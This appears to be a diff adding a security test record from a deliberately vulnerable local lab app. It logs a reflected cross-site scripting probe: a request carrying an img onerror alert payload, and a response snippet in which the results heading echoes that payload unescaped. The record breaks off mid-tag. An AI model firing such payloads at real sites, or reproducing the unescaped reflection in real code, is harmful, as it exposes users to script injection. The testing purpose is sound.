@@ -1,0 +1,45 @@
+TEST ID: XSS-REF-02
+REQUEST: GET http://127.0.0.1:3099/search?q=%3Cimg%20src%3Dx%20onerror%3Dalert('XSS-REF-02')%3E
+STATUS: 200
+RAW_REFLECTED: true
+
+--- RESPONSE SNIPPET ---
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Search - ExploitX Lab</title>
+  <link rel="stylesheet" href="/styles.css" />
+</head>
+<body>
+  <nav>
+    <a href="/">Home</a>
+    <a href="/comments">Comments</a>
+    <a href="/search">Search</a>
+    <a href="/profile">Profile</a>
+    <a href="/change-email">Change Email</a>
+    <span style="background:#dc2626;color:#fff;padding:0.15rem 0.5rem;border-radius:4px;font-size:0.78rem;font-weight:700;text-transform:uppercase;">vulnerable BUILD</span>
+    <span class="spacer"></span>
+    
+      <a href="/login">Login</a>
+    
+  </nav>
+
+
+<div class="card">
+  <h1>Search</h1>
+  <form action="/search" method="GET">
+    <label for="q">Search term</label>
+    <input id="q" name="q" type="text" value="&lt;img src=x onerror=alert(&#39;XSS-REF-02&#39;)&gt;" placeholder="Search comments or users..." />
+    <button type="submit">Search</button>
+  </form>
+</div>
+
+
+  <div class="card">
+    <h2>Results for: <code><img src=x onerror=alert('XSS-REF-02')></code></h2>
+
+    <h3>Matching Comments (0)</h3>
+    
+      <p clas
